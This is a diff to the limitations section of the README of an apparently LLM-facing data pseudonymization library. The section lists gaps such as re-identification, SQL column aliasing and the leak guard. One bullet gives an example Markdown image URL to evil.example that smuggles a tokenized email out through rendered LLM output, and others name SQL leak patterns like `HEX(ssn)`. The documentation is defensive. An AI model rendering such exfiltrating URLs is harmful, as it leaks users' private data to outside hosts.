@@ -15,7 +15,7 @@
 
 - **Not standalone legal anonymization:** Pseudonymization does not by itself make data anonymous under GDPR/HIPAA; quasi-identifiers (e.g., `zip_code + birth_date + job_title`) can still re-identify individuals.
 - **User-named subjects in prompts:** If a user types *"How is Alex Smith doing?"* in the prompt, the LLM already knows the name before any tool is called.
-- **SQL column aliasing:** Name-based policies cannot detect `SELECT ssn AS status` in raw SQL.
+- **SQL column aliasing & function exfiltration (when using `policy.check_sql`):** Installing `dbcloak[sql]` (`sqlglot`) parses SQL ASTs before execution and blocks `SELECT *`, `SELECT ssn AS status`, `HEX(ssn)`, CTE leaks, and non-read-only statements touching dropped or unclassified columns. Without `check_sql`, name-based masking on raw SQL output alone cannot detect aliased columns.
 - **Best-effort `leak_guard`:** Catches already-tokenized high-entropy strings (length `>= 4`) copied into free-text fields within the same session, but cannot catch secrets that have not yet been tokenized or arbitrary paraphrases.
 - **Output exfiltration:** If an LLM renders an unmasked value inside a Markdown image URL (e.g., `![](https://evil.example/?q=[[email-...-1]])`), unmasking restores it into the URL—sanitize rendered Markdown in your UI as usual.
 - **`preview()` is local-only:** `s.preview()` prints raw values of non-dropped fields for developer debugging; never send preview output to external logs or LLMs.
